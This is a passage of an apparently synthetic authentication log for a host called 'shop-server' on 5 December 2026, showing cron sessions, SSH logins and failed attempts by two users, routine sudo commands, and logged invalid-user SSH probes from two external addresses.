(uid=0)\n2026-12-05T04:30:15.232721+07:00 shop-server CRON[7726]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:40:15.941945+07:00 shop-server CRON[1606]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T04:50:07.746449+07:00 shop-server CRON[5198]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:00:14.608058+07:00 shop-server CRON[7920]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:07:13.906393+07:00 shop-server sshd[8065]: Invalid user tomcat from 203.0.113.201 port 38558\n2026-12-05T05:10:12.859514+07:00 shop-server CRON[8200]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T05:12:08.632073+07:00 shop-server sshd[2302]: Invalid user pi from 203.0.113.202 port 33434\n2026-12-05T05:20:06.186553+07:00 shop-server CRON[9163]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:30:02.835760+07:00 shop-server CRON[5554]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:40:09.487475+07:00 shop-server CRON[7442]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T05:50:00.569435+07:00 shop-server CRON[9601]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:00:18.886293+07:00 shop-server CRON[5848]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:10:08.294181+07:00 shop-server CRON[6955]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:13:26.571441+07:00 shop-server sshd[1990]: Invalid user ftp from 203.0.113.201 port 57660\n2026-12-05T06:20:16.311243+07:00 shop-server CRON[4130]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T06:30:16.968243+07:00 shop-server CRON[5242]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T06:40:10.396644+07:00 shop-server CRON[4044]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T06:50:00.763089+07:00 shop-server CRON[3572]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:00:15.902077+07:00 shop-server CRON[4379]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:10:07.838692+07:00 shop-server CRON[7124]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:20:17.673516+07:00 shop-server CRON[5402]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:30:17.433306+07:00 shop-server CRON[6669]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T07:40:19.347989+07:00 shop-server CRON[9137]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T07:50:11.715593+07:00 shop-server CRON[1255]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:00:20.551111+07:00 shop-server CRON[3905]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:01:17.623193+07:00 shop-server sshd[9075]: Accepted publickey for nong from 192.168.1.29 port 50795 ssh2\n2026-12-05T08:10:11.510593+07:00 shop-server CRON[6087]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:20:08.867761+07:00 shop-server CRON[4179]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T08:29:46.532808+07:00 shop-server sshd[4612]: Accepted publickey for nong from 192.168.1.23 port 43468 ssh2\n2026-12-05T08:30:14.728382+07:00 shop-server CRON[2398]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:32:13.305207+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T08:40:16.305669+07:00 shop-server CRON[4533]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:44:56.476229+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T08:49:59.210800+07:00 shop-server sshd[3755]: Accepted publickey for nong from 192.168.1.26 port 36313 ssh2\n2026-12-05T08:50:04.904802+07:00 shop-server sshd[8428]: Invalid user tomcat from 203.0.113.202 port 45284\n2026-12-05T08:50:13.701893+07:00 shop-server CRON[9672]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T08:58:10.439563+07:00 shop-server sshd[8964]: Failed password for somchai from 192.168.1.20 port 39886 ssh2\n2026-12-05T08:58:31.514002+07:00 shop-server sshd[6532]: Failed password for somchai from 192.168.1.20 port 33164 ssh2\n2026-12-05T08:58:52.175954+07:00 shop-server sshd[7927]: Accepted password for somchai from 192.168.1.20 port 36168 ssh2\n2026-12-05T09:00:01.483452+07:00 shop-server CRON[2210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:00:03.885237+07:00 shop-server CRON[6545]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:03:59.911622+07:00 shop-server sshd[5690]: Accepted publickey for somchai from 192.168.1.28 port 55700 ssh2\n2026-12-05T09:10:18.326782+07:00 shop-server CRON[8326]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T09:11:21.190668+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T09:12:02.444397+07:00 shop-server sshd[8919]: Failed password for somchai from 192.168.1.25 port 43506 ssh2\n2026-12-05T09:14:53.711241+07:00 shop-server sshd[3814]: Accepted publickey for nong from 192.168.1.27 port 55602 ssh2\n2026-12-05T09:19:19.862350+07:00 shop-server sshd[6323]: Accepted publickey for nong from 192.168.1.35 port 59588 ssh2\n2026-12-05T09:20:08.247377+07:00 shop-server CRON[7039]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:28:46.522889+07:00 shop-server sshd[8738]: Failed password for somchai from 192.168.1.23 port 44656 ssh2\n2026-12-05T09:30:07.460279+07:00 shop-server CRON[6228]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:30:10.186486+07:00 shop-server sshd[5589]: Failed password for somchai from 192.168.1.30 port 41810 ssh2\n2026-12-05T09:31:51.395080+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:34:16.406484+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:38:15.847815+07:00 shop-server sshd[8861]: Failed password for somchai from 192.168.1.22 port 34248 ssh2\n2026-12-05T09:40:12.428366+07:00 shop-server CRON[1120]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T09:44:57.786120+07:00 shop-server sshd[9966]: Accepted publickey for somchai from 192.168.1.33 port 53626 ssh2\n2026-12-05T09:46:01.627827+07:00 shop-server sshd[6585]: Failed password for nong from 192.168.1.24 port 54102 ssh2\n2026-12-05T09:49:59.560376+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T09:50:12.961406+07:00 shop-server CRON[3863]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:00:09.737949+07:00 shop-server CRON[1851]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:10:20.351448+07:00 shop-server CRON[9591]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:15:26.641510+07:00 shop-server sshd[6035]: Accepted publickey for nong from 192.168.1.23 port 32648 ssh2\n2026-12-05T10:20:10.139367+07:00 shop-server CRON[6463]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:20:51.135550+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T10:30:20.448864+07:00 shop-server CRON[6537]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:40:16.809947+07:00 shop-server CRON[3842]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T10:50:15.346844+07:00 shop-server CRON[6062]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:00:18.898990+07:00 shop-server CRON[7920]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:04:23.238759+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:09:25.261834+07:00 shop-server sshd[9689]: Accepted publickey for nong from 192.168.1.22 port 58136 ssh2\n2026-12-05T11:10:01.476612+07:00 shop-server CRON[3092]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:11:59.861613+07:00 shop-server sshd[7872]: Accepted publickey for somchai from 192.168.1.21 port 51505 ssh2\n2026-12-05T11:20:11.461840+07:00 shop-server CRON[9696]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:30:12.796685+07:00 shop-server CRON[4384]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T11:32:34.645668+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:40:03.351968+07:00 shop-server CRON[4061]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:40:27.705180+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T11:50:00.545514+07:00 shop-server CRON[6806]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T11:50:46.996808+07:00 shop-server sshd[4793]: Accepted publickey for nong from 192.168.1.39 port 50059 ssh2\n2026-12-05T11:51:52.894899+07:00 shop-server sshd[4527]: Accepted publickey for somchai from 192.168.1.39 port 49426 ssh2\n2026-12-05T11:52:00.611623+07:00 shop-server sshd[4998]: Accepted publickey for somchai from 192.168.1.33 port 58883 ssh2\n2026-12-05T11:59:31.315060+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T12:00:20.371136+07:00 shop-server CRON[4713]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:10:00.162698+07:00 shop-server CRON[4874]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:14:52.401151+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T12:20:01.956462+07:00 shop-server CRON[8026]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:24:27.860223+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T12:30:08.766784+07:00 shop-server CRON[9170]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T12:31:56.544484+07:00 shop-server sshd[4200]: Invalid user guest from 203.0.113.201 port 43650\n2026-12-05T12:40:09.519675+07:00 shop-server CRON[1288]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T12:41:22.355570+07:00 shop-server sshd[6644]: Accepted publickey for nong from 192.168.1.37 port 32660 ssh2\n2026-12-05T12:46:30.113442+07:00 shop-server sshd[6578]: Accepted publickey for somchai from 192.168.1.22 port 41853 ssh2\n2026-12-05T12:50:11.195120+07:00 shop-server CRON[6163]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T12:57:00.569990+07:00 shop-server sshd[3741]: Accepted publickey for nong from 192.168.1.36 port 45332 ssh2\n2026-12-05T13:00:18.952247+07:00 shop-server CRON[9234]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T13:06:11.692517+07:00 shop-server sshd[6726]: Invalid user ftp from 203.0.113.201 port 34061\n2026-12-05T13:07:57.864379+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T13:10:18.266019+07:00 shop-server CRON[3782]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:11:05.918138+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:12:26.290985+07:00 shop-server sshd[3976]: Accepted publickey for nong from 192.168.1.29 port 43318 ssh2\n2026-12-05T13:12:59.786839+07:00 shop-server sshd[5268]: Accepted publickey for somchai from 192.168.1.27 port 57560 ssh2\n2026-12-05T13:20:14.113639+07:00 shop-server CRON[6452]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:25:57.827756+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:30:09.990862+07:00 shop-server CRON[4830]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:37:01.960716+07:00 shop-server sshd[1049]: Failed password for nong from 192.168.1.32 port 34887 ssh2\n2026-12-05T13:37:32.802074+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T13:38:57.230948+07:00 shop-server sshd[6466]: Accepted publickey for somchai from 192.168.1.21 port 31196 ssh2\n2026-12-05T13:40:17.370364+07:00 shop-server CRON[6434]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T13:50:01.171723+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T13:50:14.809087+07:00 shop-server CRON[2107]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T13:52:39.841780+07:00 shop-server sshd[8953]: Accepted publickey for nong from 192.168.1.20 port 59033 ssh2\n2026-12-05T13:54:38.361862+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T14:00:12.809790+07:00 shop-server CRON[3101]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:04:27.962955+07:00 shop-server sshd[2688]: Invalid user ftp from 203.0.113.202 port 57338\n2026-12-05T14:05:16.531504+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T14:10:18.745964+07:00 shop-server CRON[6011]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:15:21.682870+07:00 shop-server sshd[3804]: Accepted publickey for nong from 192.168.1.39 port 36896 ssh2\n2026-12-05T14:20:03.267677+07:00 shop-server CRON[5143]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:30:01.656470+07:00 shop-server CRON[2416]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T14:30:26.429784+07:00 shop-server sshd[8983]: Failed password for nong from 192.168.1.29 port 39820 ssh2\n2026-12-05T14:32:41.787639+07:00 shop-server sshd[9810]: Accepted publickey for somchai from 192.168.1.24 port 47002 ssh2\n2026-12-05T14:40:08.852679+07:00 shop-server CRON[8393]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:50:09.546761+07:00 shop-server CRON[9636]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T14:52:51.747156+07:00 shop-server sshd[2774]: Accepted publickey for somchai from 192.168.1.22 port 44216 ssh2\n2026-12-05T14:53:50.905024+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:00:12.577523+07:00 shop-server CRON[8942]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:05:53.346939+07:00 shop-server sshd[2000]: Accepted publickey for somchai from 192.168.1.29 port 34924 ssh2\n2026-12-05T15:10:07.814274+07:00 shop-server CRON[2653]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:12:37.494803+07:00 shop-server sshd[6743]: Accepted publickey for nong from 192.168.1.32 port 58229 ssh2\n2026-12-05T15:14:00.665709+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:17:50.403191+07:00 shop-server sshd[6245]: Accepted publickey for somchai from 192.168.1.23 port 32867 ssh2\n2026-12-05T15:20:11.602425+07:00 shop-server CRON[6023]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:20:38.855505+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:20:40.410716+07:00 shop-server sshd[6278]: Accepted publickey for nong from 192.168.1.28 port 57928 ssh2\n2026-12-05T15:23:12.543973+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:24:59.215549+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T15:28:06.846281+07:00 shop-server sshd[2503]: Failed password for somchai from 192.168.1.40 port 46306 ssh2\n2026-12-05T15:29:56.578945+07:00 shop-server sshd[4628]: Accepted publickey for nong from 192.168.1.37 port 30441 ssh2\n2026-12-05T15:30:10.700082+07:00 shop-server CRON[1442]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T15:34:01.455270+07:00 shop-server sshd[2464]: Accepted publickey for nong from 192.168.1.34 port 30556 ssh2\n2026-12-05T15:40:02.864676+07:00 shop-server CRON[7462]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:48:08.707123+07:00 shop-server sshd[2457]: Failed password for nong from 192.168.1.32 port 48247 ssh2\n2026-12-05T15:48:31.268598+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:49:53.995985+07:00 shop-server sshd[4876]: Invalid user pi from 203.0.113.202 port 58127\n2026-12-05T15:50:16.113997+07:00 shop-server CRON[1231]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T15:52:22.221887+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:53:14.385526+07:00 shop-server sshd[1944]: Invalid user pi from 203.0.113.202 port 54613\n2026-12-05T15:56:04.679267+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T15:58:43.228725+07:00 shop-server sshd[5021]: Failed password for nong from 192.168.1.29 port 58239 ssh2\n2026-12-05T16:00:03.669462+07:00 shop-server CRON[5086]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T16:04:07.655562+07:00 shop-server sshd[9968]: Invalid user guest from 203.0.113.201 port 50245\n2026-12-05T16:07:07.738242+07:00 shop-server sshd[1147]: Failed password for somchai from 192.168.1.39 port 47425 ssh2\n2026-12-05T16:08:16.856797+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T16:10:08.215385+07:00 shop-server CRON[4923]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:18:48.474117+07:00 shop-server sshd[3891]: Accepted publickey for somchai from 192.168.1.24 port 53935 ssh2\n2026-12-05T16:20:15.644904+07:00 shop-server CRON[9639]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:21:20.733974+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T16:30:04.697661+07:00 shop-server CRON[6081]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:34:18.266351+07:00 shop-server sshd[8443]: Failed password for nong from 192.168.1.39 port 33574 ssh2\n2026-12-05T16:40:12.353934+07:00 shop-server CRON[9042]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T16:44:56.844945+07:00 shop-server sshd[5828]: Accepted publickey for nong from 192.168.1.27 port 35026 ssh2\n2026-12-05T16:50:14.236716+07:00 shop-server CRON[9570]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T16:51:08.968019+07:00 shop-server sshd[7075]: Accepted publickey for nong from 192.168.1.22 port 55318 ssh2\n2026-12-05T16:51:30.813830+07:00 shop-server sshd[5448]: Accepted publickey for somchai from 192.168.1.39 port 59237 ssh2\n2026-12-05T16:59:14.143112+07:00 shop-server sshd[5558]: Accepted publickey for nong from 192.168.1.32 port 52046 ssh2\n2026-12-05T17:00:02.521961+07:00 shop-server CRON[7089]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:04:12.803160+07:00 shop-server sshd[7073]: Accepted publickey for somchai from 192.168.1.30 port 49820 ssh2\n2026-12-05T17:06:45.473604+07:00 shop-server sshd[3132]: Accepted publickey for somchai from 192.168.1.31 port 33851 ssh2\n2026-12-05T17:10:06.760321+07:00 shop-server CRON[8447]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:17:19.329428+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T17:20:13.862686+07:00 shop-server CRON[8105]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:21:59.450168+07:00 shop-server sshd[3662]: Accepted publickey for nong from 192.168.1.32 port 49359 ssh2\n2026-12-05T17:25:58.283229+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T17:30:01.361871+07:00 shop-server CRON[7773]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T17:30:24.242608+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:33:23.724480+07:00 shop-server sshd[8574]: Accepted publickey for somchai from 192.168.1.30 port 49150 ssh2\n2026-12-05T17:34:08.321138+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:35:23.388269+07:00 shop-server sshd[2618]: Accepted publickey for somchai from 192.168.1.36 port 46387 ssh2\n2026-12-05T17:37:46.842484+07:00 shop-server sshd[1140]: Accepted publickey for somchai from 192.168.1.30 port 45147 ssh2\n2026-12-05T17:40:09.905687+07:00 shop-server CRON[7929]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:40:28.324389+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:43:12.879900+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T17:45:24.257239+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:47:04.810937+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/apt update\n2026-12-05T17:50:10.736963+07:00 shop-server CRON[4715]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T17:51:19.964060+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/systemctl status nginx\n2026-12-05T17:54:04.969564+07:00 shop-server sshd[5462]: Invalid user tomcat from 203.0.113.201 port 35537\n2026-12-05T18:00:20.885275+07:00 shop-server CRON[2356]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:04:15.188336+07:00 shop-server sudo:     somchai : TTY=pts/0 ; PWD=/home/somchai ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog\n2026-12-05T18:10:12.833744+07:00 shop-server CRON[4334]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:20:01.398480+07:00 shop-server CRON[8872]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T18:30:01.129794+07:00 shop-server CRON[2023]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T18:40:16.965491+07:00 shop-server CRON[9056]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T18:50:04.748982+07:00 shop-server CRON[5201]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:00:17.773080+07:00 shop-server CRON[3997]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T19:10:02.771497+07:00 shop-server CRON[7122]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:13:54.190996+07:00 shop-server sshd[5902]: Invalid user pi from 203.0.113.202 port 54066\n2026-12-05T19:20:09.603518+07:00 shop-server CRON[3376]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:30:16.270583+07:00 shop-server CRON[4863]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T19:31:50.940214+07:00 shop-server sshd[5569]: Invalid user guest from 203.0.113.201 port 40960\n2026-12-05T19:36:06.620569+07:00 shop-server sshd[5588]: Invalid user guest from 203.0.113.202 port 32964\n2026-12-05T19:40:12.719442+07:00 shop-server CRON[1658]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T19:50:19.263918+07:00 shop-server CRON[8507]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:00:15.593524+07:00 shop-server CRON[5981]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:10:09.974675+07:00 shop-server CRON[8569]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:20:19.657717+07:00 shop-server CRON[5498]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:30:02.505601+07:00 shop-server CRON[3368]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T20:38:46.404203+07:00 shop-server sshd[8934]: Invalid user tomcat from 203.0.113.202 port 30368\n2026-12-05T20:40:14.553129+07:00 shop-server CRON[8484]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T20:48:03.866537+07:00 shop-server sshd[6490]: Invalid user pi from 203.0.113.201 port 36331\n2026-12-05T20:50:01.678967+07:00 shop-server CRON[9390]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T21:00:09.830675+07:00 shop-server CRON[7225]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T21:10:01.838504+07:00 shop-server CRON[3860]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:20:18.697386+07:00 shop-server CRON[4605]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:30:06.871987+07:00 shop-server CRON[2652]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:40:16.148424+07:00 shop-server CRON[3872]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T21:50:14.478895+07:00 shop-server CRON[8221]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:00:18.234707+07:00 shop-server CRON[7904]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:10:11.785124+07:00 shop-server CRON[8948]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:20:10.865654+07:00 shop-server CRON[5976]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:30:09.567737+07:00 shop-server CRON[8454]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:40:01.763267+07:00 shop-server CRON[6420]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T22:50:13.850446+07:00 shop-server CRON[7877]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:00:00.848311+07:00 shop-server CRON[6777]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:10:01.909808+07:00 shop-server CRON[3162]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:20:14.828709+07:00 shop-server CRON[9979]: 